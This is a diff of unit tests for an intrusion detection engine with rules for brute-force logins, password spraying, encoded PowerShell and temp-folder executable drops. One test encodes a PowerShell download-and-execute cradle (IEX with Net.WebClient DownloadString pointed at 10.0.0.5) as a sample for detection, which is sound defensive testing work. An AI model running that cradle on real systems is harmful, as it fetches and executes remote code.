@@ -129,7 +129,9 @@ class BruteForceTests(unittest.TestCase):
                    host="LAB-PC-05", user="svc") + fails(8, start=T0 + 300, step=2, user="root", ip="198.51.100.9"))
         events += attacks
         rng.shuffle(events)
-        out = DetectionEngine(thresholds()).evaluate(events)
+        # The isolated failures reuse each 172.16.x.1 source for many usernames, which *is* password
+        # spraying; this test is about brute-force accuracy, so spraying is off here (see SprayingTests).
+        out = DetectionEngine(thresholds(password_spraying__enabled=False)).evaluate(events)
         self.assertEqual(len(out.alerts), 3)
         self.assertEqual(sorted(len(p.events) for p in out.alerts), [6, 7, 8])
         self.assertEqual(sorted(p.alert.severity for p in out.alerts), ["CRITICAL", "CRITICAL", "HIGH"])
@@ -162,7 +164,7 @@ class EncodedCommandTests(unittest.TestCase):
         a = out.alerts[0].alert
         self.assertEqual((a.severity, a.category, a.rule_id), ("HIGH", "Encoded Command", "ENCODED_PS_01"))
         self.assertIn('"decoded_command": "Write-Host hi"', a.evidence_json)
-        self.assertTrue(a.summary.endswith("(FR-06)"))
+        self.assertNotIn("FR-0", a.summary)
 
     def test_critical_keyword_and_variants(self) -> None:
         payload = enc("IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.5/a')")
@@ -211,12 +213,18 @@ class TempDropTests(unittest.TestCase):
                                                                            "TEMP_EXEC_01", "FR-07"))
         self.assertEqual(a.summary, "C:\\Temp\\setup_patch_x64.exe created")
         self.assertEqual(out.scan_requests[0][1], "C:\\Temp\\setup_patch_x64.exe")
-        self.assertEqual(ev.rule_match, "Temp Folder Executable (FR-07)")
+        self.assertEqual(ev.rule_match, "Temp Folder Executable")
 
     def test_ignored_cases(self) -> None:
         out = self.engine.evaluate([self.drop("C:\\Temp\\notes.txt"), self.drop("C:\\Program Files\\App\\app.exe"),
                                     self.drop("C:\\Users\\a\\Downloads\\x.ps1", T0 + 1)])
         self.assertEqual([p.alert.file_path for p in out.alerts], ["C:\\Users\\a\\Downloads\\x.ps1"])
+
+    def test_powershell_policy_probe_is_excluded(self) -> None:
+        # Seen 33x in the benign replay of the live database: PowerShell's execution-policy probe.
+        probe = self.drop("C:\\Users\\a\\AppData\\Local\\Temp\\__PSScriptPolicyTest_ntrmn50p.5o4.ps1")
+        self.assertEqual(self.engine.evaluate([probe]).alerts, [])
+        self.assertEqual(len(self.engine.evaluate([self.drop("C:\\Users\\a\\Downloads\\start.bat")]).alerts), 1)
 
     def test_dedup_within_cooldown_and_auto_scan_flag(self) -> None:
         out = self.engine.evaluate([self.drop("C:\\Temp\\a.exe"), self.drop("C:\\Temp\\a.exe", T0 + 10)])
@@ -228,8 +236,11 @@ class TempDropTests(unittest.TestCase):
 class EngineTests(unittest.TestCase):
     def test_active_rules_and_rule_failure_isolated(self) -> None:
         eng = DetectionEngine(thresholds())
-        self.assertEqual([r["rule_id"] for r in eng.active_rules()],
-                         [BruteForceRule.rule_id, EncodedPowerShellRule.rule_id, SuspiciousTempDropRule.rule_id])
+        ids = [r["rule_id"] for r in eng.active_rules()]
+        self.assertEqual(ids[:3], [BruteForceRule.rule_id, EncodedPowerShellRule.rule_id,
+                                   SuspiciousTempDropRule.rule_id])
+        self.assertIn("PASSWORD_SPRAY_01", ids)
+        self.assertTrue(any(i.startswith("SIGMA_") for i in ids))
 
         class Boom(BruteForceRule):
             def evaluate(self, ev, out):  # noqa: ANN001
